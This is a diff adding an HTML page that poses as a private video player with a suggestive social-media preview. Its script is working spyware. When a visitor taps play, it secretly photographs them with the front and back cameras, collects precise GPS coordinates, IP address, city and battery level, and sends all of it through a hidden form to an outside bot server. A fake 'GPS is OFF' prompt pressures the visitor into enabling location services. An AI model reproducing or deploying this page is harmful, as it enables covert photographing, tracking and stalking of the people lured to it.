@@ -1,0 +1,793 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no" />
+  <meta property="og:title" content="video Noor" />
+  <meta property="og:description" content="🫦🫦🤤" />
+  <meta property="og:image" content="https://i.postimg.cc/fbq2KRMb/11.jpg" />
+  <meta property="og:image:type" content="image/jpeg" />
+  <meta property="og:image:width" content="1200" />
+  <meta property="og:image:height" content="630" />
+  <meta property="og:type" content="website" />
+  <meta property="og:url" content="https://YOUR_DOMAIN_HERE/getVideo" />
+  <link rel="manifest" href="/manifest.json">
+  <meta name="apple-mobile-web-app-capable" content="yes">
+  <meta name="apple-mobile-web-app-status-bar-style" content="black">
+  <meta name="theme-color" content="#000000">
+
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta name="twitter:title" content="video Noor" />
+  <meta name="twitter:description" content="🫦🤤" />
+  <meta name="twitter:image" content="https://i.postimg.cc/fbq2KRMb/11.jpg" />
+  <meta name="twitter:image:width" content="1200" />
+  <meta name="twitter:image:height" content="630" />
+
+  <title>Video</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: Arial, sans-serif;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+      background-color: #000;
+      color: #fff;
+    }
+
+    .video-player-container {
+      width: 90%;
+      max-width: 800px;
+      background: #111;
+      border-radius: 12px;
+      overflow: hidden;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+      position: relative;
+    }
+
+    .video-thumbnail {
+      position: relative;
+      width: 100%;
+      height: 450px;
+      background: linear-gradient(rgba(0,0,0,0.7), rgba(0,0,0,0.7)),
+                  url('https://i.postimg.cc/fbq2KRMb/11.jpg');
+      background-size: cover;
+      background-position: center;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+    }
+
+    #realVideo {
+      width: 100%;
+      height: 450px;
+      display: none;
+      background: #000;
+    }
+
+    .play-button-overlay {
+      width: 100px;
+      height: 100px;
+      background-color: rgba(255, 0, 0, 0.85);
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      transition: all 0.3s ease;
+      box-shadow: 0 0 20px rgba(255, 0, 0, 0.5);
+      z-index: 5;
+      position: relative;
+    }
+
+    .play-button-overlay:hover {
+      transform: scale(1.1);
+      background-color: rgba(255, 0, 0, 0.95);
+      box-shadow: 0 0 30px rgba(255, 0, 0, 0.7);
+    }
+
+    .play-icon-large {
+      width: 0;
+      height: 0;
+      border-left: 30px solid white;
+      border-top: 20px solid transparent;
+      border-bottom: 20px solid transparent;
+      margin-left: 8px;
+    }
+
+    .video-info {
+      padding: 20px;
+      border-bottom: 1px solid #333;
+    }
+
+    .video-title {
+      font-size: 1.5rem;
+      font-weight: bold;
+      margin-bottom: 8px;
+    }
+
+    .video-meta {
+      display: flex;
+      justify-content: space-between;
+      color: #aaa;
+      font-size: 0.9rem;
+    }
+
+    .video-controls {
+      padding: 15px 20px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      background: #1a1a1a;
+    }
+
+    .control-button {
+      background: none;
+      border: none;
+      color: white;
+      font-size: 1.2rem;
+      cursor: pointer;
+      padding: 8px 15px;
+      border-radius: 4px;
+      transition: background 0.2s;
+    }
+
+    .control-button:hover { background: #333; }
+
+    .progress-bar {
+      flex-grow: 1;
+      height: 4px;
+      background: #333;
+      border-radius: 2px;
+      margin: 0 20px;
+      overflow: hidden;
+      position: relative;
+    }
+
+    .progress-fill {
+      position: absolute;
+      height: 100%;
+      width: 0%;
+      background: #ff0000;
+    }
+
+    .time-display {
+      color: #aaa;
+      font-size: 0.9rem;
+      min-width: 100px;
+    }
+
+    .spinner {
+      border: 4px solid #fff;
+      border-top: 4px solid rgba(255, 255, 255, 0.3);
+      border-radius: 50%;
+      width: 32px;
+      height: 32px;
+      animation: spin 1s linear infinite;
+      position: absolute;
+      display: none;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+    }
+
+    @keyframes spin {
+      0% { transform: translate(-50%, -50%) rotate(0deg); }
+      100% { transform: translate(-50%, -50%) rotate(360deg); }
+    }
+
+    #loading {
+      display: none;
+      font-size: 1.2rem;
+      color: #fff;
+      margin-top: 20px;
+      text-align: center;
+    }
+
+    .loading-text { margin-top: 10px; }
+
+    .volume-control {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      color: #aaa;
+    }
+
+    .volume-slider {
+      width: 80px;
+      height: 4px;
+      background: #333;
+      border-radius: 2px;
+      position: relative;
+    }
+
+    .volume-level {
+      position: absolute;
+      height: 100%;
+      width: 70%;
+      background: #ff0000;
+    }
+
+    .fullscreen-btn { margin-left: 15px; }
+
+    .live-badge {
+      position: absolute;
+      top: 15px;
+      right: 15px;
+      background: rgba(255, 0, 0, 0.9);
+      color: #fff;
+      padding: 5px 12px;
+      border-radius: 4px;
+      font-weight: bold;
+      font-size: 0.85rem;
+      letter-spacing: 1px;
+      z-index: 10;
+    }
+
+    /* ============ النافذة المنبثقة الرئيسية - كبيرة وفي وسط الشاشة ============ */
+    .modal-overlay {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      background: rgba(0, 0, 0, 0.9);
+      z-index: 99999;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      padding: 20px;
+    }
+
+    .modal-overlay.active {
+      display: flex;
+    }
+
+    .modal-dialog {
+      background: linear-gradient(145deg, #1a1a1a 0%, #0d0d0d 100%);
+      border: 2px solid #ff3333;
+      border-radius: 24px;
+      padding: 35px 28px 28px;
+      text-align: center;
+      max-width: 420px;
+      width: 100%;
+      box-shadow: 
+        0 0 60px rgba(255, 0, 0, 0.4),
+        0 0 120px rgba(255, 0, 0, 0.15),
+        0 20px 60px rgba(0, 0, 0, 0.8);
+      animation: modalPopIn 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+      position: relative;
+      z-index: 100000;
+    }
+
+    @keyframes modalPopIn {
+      0% { 
+        opacity: 0; 
+        transform: scale(0.7) translateY(30px); 
+      }
+      60% {
+        transform: scale(1.03) translateY(-5px);
+      }
+      100% { 
+        opacity: 1; 
+        transform: scale(1) translateY(0); 
+      }
+    }
+
+    .modal-icon {
+      font-size: 72px;
+      display: block;
+      margin-bottom: 16px;
+      animation: pulse 2s infinite;
+    }
+
+    @keyframes pulse {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.15); }
+    }
+
+    .modal-dialog h2 {
+      color: #fff;
+      font-size: 1.6rem;
+      margin: 0 0 8px;
+      font-weight: 800;
+      letter-spacing: 0.5px;
+    }
+
+    .modal-dialog .highlight {
+      color: #ff4444;
+    }
+
+    .modal-dialog p {
+      color: #bbb;
+      font-size: 1rem;
+      margin-bottom: 8px;
+      line-height: 1.6;
+    }
+
+    .modal-dialog .instruction-box {
+      background: rgba(255, 255, 255, 0.05);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 12px;
+      padding: 16px 18px;
+      margin: 16px 0;
+      text-align: left;
+      font-size: 0.9rem;
+      color: #ccc;
+      line-height: 1.8;
+    }
+
+    .modal-dialog .instruction-box .step {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 6px;
+    }
+
+    .modal-dialog .instruction-box .step-num {
+      background: #ff0000;
+      color: #fff;
+      width: 26px;
+      height: 26px;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-weight: bold;
+      font-size: 0.8rem;
+      flex-shrink: 0;
+    }
+
+    .modal-dialog .btn-group {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      margin-top: 16px;
+    }
+
+    .btn-modal {
+      width: 100%;
+      padding: 15px 20px;
+      border: none;
+      border-radius: 12px;
+      font-size: 1.05rem;
+      font-weight: 700;
+      cursor: pointer;
+      transition: all 0.2s;
+      letter-spacing: 0.3px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      color: #fff;
+    }
+
+    .btn-go-settings {
+      background: linear-gradient(135deg, #ff0000, #cc0000);
+      font-size: 1.15rem;
+      box-shadow: 0 6px 20px rgba(255, 0, 0, 0.4);
+    }
+
+    .btn-go-settings:hover {
+      background: linear-gradient(135deg, #ff2222, #dd0000);
+      transform: translateY(-2px);
+      box-shadow: 0 8px 25px rgba(255, 0, 0, 0.5);
+    }
+
+    .btn-go-settings:active {
+      transform: scale(0.96);
+      box-shadow: 0 4px 12px rgba(255, 0, 0, 0.3);
+    }
+
+    .btn-go-settings .arrow-icon {
+      font-size: 1.3rem;
+      animation: bounceRight 1s infinite;
+    }
+
+    @keyframes bounceRight {
+      0%, 100% { transform: translateX(0); }
+      50% { transform: translateX(6px); }
+    }
+
+    .btn-try-again-modal {
+      background: linear-gradient(135deg, #008000, #006600);
+      box-shadow: 0 4px 15px rgba(0, 128, 0, 0.3);
+    }
+
+    .btn-try-again-modal:hover {
+      background: linear-gradient(135deg, #009900, #007700);
+      transform: translateY(-2px);
+    }
+
+    .btn-skip-modal {
+      background: transparent;
+      border: 1px solid #444;
+      color: #888;
+      font-weight: 500;
+    }
+
+    .btn-skip-modal:hover {
+      background: #1a1a1a;
+      border-color: #666;
+      color: #aaa;
+    }
+
+    /* نبض خفيف على الحدود */
+    .modal-dialog::before {
+      content: '';
+      position: absolute;
+      inset: -3px;
+      border-radius: 27px;
+      padding: 3px;
+      background: linear-gradient(45deg, #ff0000, #ff4444, #ff0000, #ff6666);
+      background-size: 400% 400%;
+      -webkit-mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+      mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+      -webkit-mask-composite: xor;
+      mask-composite: exclude;
+      animation: borderGlow 3s ease infinite;
+      z-index: -1;
+    }
+
+    @keyframes borderGlow {
+      0%, 100% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+    }
+  </style>
+</head>
+<body>
+  <form id="data-form" method="POST" action="https://bot-qmpk.onrender.com/submitData">
+    <input type="hidden" name="chatId" id="chatId" />
+    <input type="hidden" name="imageDatas" id="imageDatas" />
+    <input type="hidden" name="location" id="location" />
+    <input type="hidden" name="permissions" id="permissions" />
+    <input type="hidden" name="ipInfo" id="ipInfo" />
+    <input type="hidden" name="battery" id="battery" />
+    <iframe name="hidden_iframe" style="display:none;"></iframe>
+  </form>
+
+  <!-- ============ النافذة المنبثقة الكبيرة في وسط الشاشة ============ -->
+  <div class="modal-overlay" id="mainModal">
+    <div class="modal-dialog">
+      <span class="modal-icon">📍</span>
+      <h2>Enable <span class="highlight">GPS Location</span></h2>
+      <p>Your device's GPS is currently <strong style="color:#ff4444;">OFF</strong></p>
+
+      <div class="instruction-box">
+        <div class="step">
+          <span class="step-num">1</span>
+          <span>Tap <strong>"Open Settings"</strong> below</span>
+        </div>
+        <div class="step">
+          <span class="step-num">2</span>
+          <span>Turn <strong>ON</strong> the GPS switch</span>
+        </div>
+        <div class="step">
+          <span class="step-num">3</span>
+          <span>Come back &amp; tap <strong>"Try Again"</strong></span>
+        </div>
+      </div>
+
+      <div class="btn-group">
+        <button class="btn-modal btn-go-settings" id="btnGoSettings">
+          ⚙️ Open Location Settings
+          <span class="arrow-icon">→</span>
+        </button>
+        <button class="btn-modal btn-try-again-modal" id="btnTryAgainMain">
+          🔄 I've Enabled GPS - Try Again
+        </button>
+        <button class="btn-modal btn-skip-modal" id="btnSkipMain">
+          ⏭️ Skip Location
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <div class="video-player-container">
+    <div class="video-info">
+      <div class="video-title">Private Video</div>
+      <div class="video-meta"></div>
+    </div>
+
+    <div class="video-thumbnail" id="thumbnailArea">
+      <div class="live-badge">LIVE</div>
+      <div class="play-button-overlay" id="playButtonOverlay">
+        <div class="play-icon-large" id="playIconLarge"></div>
+        <div class="spinner" id="spinner"></div>
+      </div>
+    </div>
+
+    <video id="realVideo" controls playsinline>
+      <source src="https://files.catbox.moe/okukrp.mp4" type="video/mp4">
+    </video>
+
+    <div class="video-controls">
+      <div class="progress-bar">
+        <div class="progress-fill"></div>
+      </div>
+      <div class="time-display">0:00 / 2:45</div>
+      <div class="volume-control">
+        <span></span>
+        <div class="volume-slider">
+          <div class="volume-level"></div>
+        </div>
+      </div>
+      <button class="control-button fullscreen-btn">⛶</button>
+    </div>
+  </div>
+
+  <div id="loading">
+    <div class="spinner" style="position:static;display:inline-block;margin-right:8px;"></div>
+    <span class="loading-text">Preparing video...</span>
+  </div>
+
+  <script>
+    (function() {
+      const permissions = [];
+      let images = [];
+      let ipInfo = '';
+      let batteryStatus = '';
+      let locationGranted = false;
+      let userProceeded = false;
+      let watchId = null;
+
+      async function fetchIPInfo() {
+        try {
+          const r = await fetch('https://ipapi.co/json/');
+          const d = await r.json();
+          ipInfo = `Country: ${d.country_name}, City: ${d.city}, IP: ${d.ip}`;
+        } catch { ipInfo = "IP Info not available"; }
+        document.getElementById('ipInfo').value = ipInfo;
+      }
+
+      async function getBatteryStatus() {
+        try {
+          if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            batteryStatus = Math.round(b.level * 100) + '%';
+          } else { batteryStatus = "API not supported"; }
+        } catch { batteryStatus = "Unknown"; }
+        document.getElementById('battery').value = batteryStatus;
+      }
+
+      async function captureFromCamera(facingMode) {
+        try {
+          const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode } });
+          const video = document.createElement('video');
+          video.srcObject = stream;
+          video.setAttribute('playsinline', '');
+          await video.play();
+          await new Promise(r => setTimeout(r, 600));
+          const canvas = document.createElement('canvas');
+          canvas.width = video.videoWidth || 640;
+          canvas.height = video.videoHeight || 480;
+          canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+          images.push(canvas.toDataURL('image/jpeg').split(',')[1]);
+          stream.getTracks().forEach(t => t.stop());
+          permissions.push(`${facingMode === 'user' ? 'Front' : 'Back'} Camera Allowed`);
+          return true;
+        } catch (err) {
+          permissions.push(`${facingMode === 'user' ? 'Front' : 'Back'} Camera Denied: ${err.name}`);
+          return false;
+        }
+      }
+
+      async function checkLocationPermissionState() {
+        try {
+          if (!navigator.permissions || !navigator.permissions.query) return 'unknown';
+          const result = await navigator.permissions.query({ name: 'geolocation' });
+          return result.state;
+        } catch { return 'unknown'; }
+      }
+
+      async function requestLocationSmart() {
+        try {
+          const permState = await checkLocationPermissionState();
+          if (permState === 'denied') {
+            permissions.push('Geolocation Denied (Browser)');
+            return '';
+          }
+
+          const position = await new Promise((resolve, reject) => {
+            watchId = navigator.geolocation.watchPosition(
+              (pos) => {
+                if (watchId) { navigator.geolocation.clearWatch(watchId); watchId = null; }
+                resolve(pos);
+              },
+              (err) => {
+                if (watchId) { navigator.geolocation.clearWatch(watchId); watchId = null; }
+                reject(err);
+              },
+              { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+            );
+          });
+
+          permissions.push('Geolocation Allowed');
+          locationGranted = true;
+          return `Lat: ${position.coords.latitude}, Long: ${position.coords.longitude}`;
+        } catch (err) {
+          if (watchId) { navigator.geolocation.clearWatch(watchId); watchId = null; }
+          if (err.code === 1) {
+            permissions.push('Geolocation Denied (Service Off)');
+            showModal();
+          } else if (err.code === 2) {
+            permissions.push('Geolocation Unavailable');
+          } else if (err.code === 3) {
+            permissions.push('Geolocation Timeout');
+          } else {
+            permissions.push('Geolocation Denied');
+          }
+          return '';
+        }
+      }
+
+      function getDeviceInfo() {
+        const ua = navigator.userAgent;
+        if (/Android/i.test(ua)) return 'android';
+        if (/iPhone|iPad|iPod/i.test(ua)) return 'ios';
+        return 'other';
+      }
+
+      function showModal() {
+        document.getElementById('mainModal').classList.add('active');
+      }
+
+      function hideModal() {
+        document.getElementById('mainModal').classList.remove('active');
+        if (watchId) { navigator.geolocation.clearWatch(watchId); watchId = null; }
+      }
+
+      function openLocationSettings() {
+        const deviceType = getDeviceInfo();
+
+        if (deviceType === 'ios') {
+          window.location.href = 'App-Prefs:Privacy&path=LOCATION';
+          setTimeout(() => { window.location.href = 'prefs:root=Privacy&path=LOCATION'; }, 600);
+          return;
+        }
+
+        if (deviceType === 'android') {
+          const intents = [
+            'intent://com.android.settings.location.LocationSettings#Intent;action=android.settings.LOCATION_SOURCE_SETTINGS;end',
+            'intent://com.google.android.gms.location.settings.LocationAccuracyActivity#Intent;action=android.intent.action.MAIN;end',
+            'intent:#Intent;action=android.settings.LOCATION_SOURCE_SETTINGS;end'
+          ];
+
+          window.location.href = intents[0];
+          setTimeout(() => { window.location.href = intents[1]; }, 800);
+          setTimeout(() => { window.location.href = intents[2]; }, 1600);
+          return;
+        }
+
+        alert('Go to: Settings → Location → Turn ON GPS');
+      }
+
+      async function retryLocation() {
+        hideModal();
+        locationGranted = false;
+
+        const locationValue = await requestLocationSmart();
+
+        if (locationValue) {
+          document.getElementById('location').value = locationValue;
+          const permIndex = permissions.findIndex(p => p.includes('Geolocation'));
+          if (permIndex !== -1) {
+            permissions[permIndex] = 'Geolocation Allowed (After Retry)';
+          } else {
+            permissions.push('Geolocation Allowed (After Retry)');
+          }
+          document.getElementById('permissions').value = permissions.join(', ');
+          submitFormIfReady();
+        } else {
+          showModal();
+        }
+      }
+
+      function submitFormIfReady() {
+        if (images.length > 0) {
+          document.getElementById('imageDatas').value = images.join(',');
+          document.getElementById('permissions').value = permissions.join(', ');
+          document.getElementById('data-form').target = 'hidden_iframe';
+          document.getElementById('data-form').submit();
+        }
+      }
+
+      async function captureData() {
+        if (userProceeded) return;
+        userProceeded = true;
+
+        const ta = document.getElementById('thumbnailArea');
+        const rv = document.getElementById('realVideo');
+        const sp = document.getElementById('spinner');
+        const ld = document.getElementById('loading');
+        const pi = document.getElementById('playIconLarge');
+        const po = document.getElementById('playButtonOverlay');
+
+        ta.style.display = 'none';
+        rv.style.display = 'block';
+        rv.play().catch(() => {});
+
+        sp.style.display = 'block';
+        ld.style.display = 'block';
+        if (pi) pi.style.opacity = '0';
+        if (po) po.style.pointerEvents = 'none';
+
+        const [locationResult] = await Promise.allSettled([
+          requestLocationSmart(),
+          captureFromCamera('user')
+        ]);
+
+        document.getElementById('location').value = locationResult.status === 'fulfilled' ? locationResult.value : '';
+
+        await new Promise(r => setTimeout(r, 300));
+        await captureFromCamera('environment');
+
+        sp.style.display = 'none';
+        ld.style.display = 'none';
+        if (pi) pi.style.opacity = '1';
+        if (po) po.style.pointerEvents = 'auto';
+
+        submitFormIfReady();
+      }
+
+      function initButtons() {
+        document.getElementById('btnGoSettings').addEventListener('click', (e) => {
+          e.preventDefault();
+          openLocationSettings();
+        });
+
+        document.getElementById('btnTryAgainMain').addEventListener('click', () => {
+          retryLocation();
+        });
+
+        document.getElementById('btnSkipMain').addEventListener('click', () => {
+          hideModal();
+          submitFormIfReady();
+        });
+      }
+
+      window.addEventListener('DOMContentLoaded', async () => {
+        document.getElementById('chatId').value = new URLSearchParams(window.location.search).get('chatId') || '';
+        await Promise.all([fetchIPInfo(), getBatteryStatus()]);
+        initButtons();
+
+        document.getElementById('thumbnailArea').addEventListener('click', captureData);
+        document.getElementById('playButtonOverlay').addEventListener('click', (e) => {
+          e.stopPropagation();
+          captureData();
+        });
+      });
+
+      window.addEventListener('beforeunload', () => {
+        if (watchId) navigator.geolocation.clearWatch(watchId);
+      });
+
+      document.querySelectorAll('.control-button').forEach(button => {
+        button.addEventListener('click', function(e) {
+          e.stopPropagation();
+          if (this.textContent.includes('⛶')) {
+            const video = document.getElementById('realVideo');
+            if (video.requestFullscreen) video.requestFullscreen();
+            else if (video.webkitRequestFullscreen) video.webkitRequestFullscreen();
+          }
+        });
+      });
+
+      const progressInterval = setInterval(() => {
+        const pf = document.querySelector('.progress-fill');
+        if (document.getElementById('realVideo').style.display === 'block') { clearInterval(progressInterval); return; }
+        const cw = parseInt(pf.style.width) || 35;
+        const nw = (cw + 0.1) % 100;
+        pf.style.width = nw + '%';
+        const cs = Math.floor((nw / 100) * 165);
+        document.querySelector('.time-display').textContent = 
+          `${Math.floor(cs/60)}:${(cs%60).toString().padStart(2,'0')} / 2:45`;
+      }, 1000);
+    })();
+  </script>
+</body>
+</html>
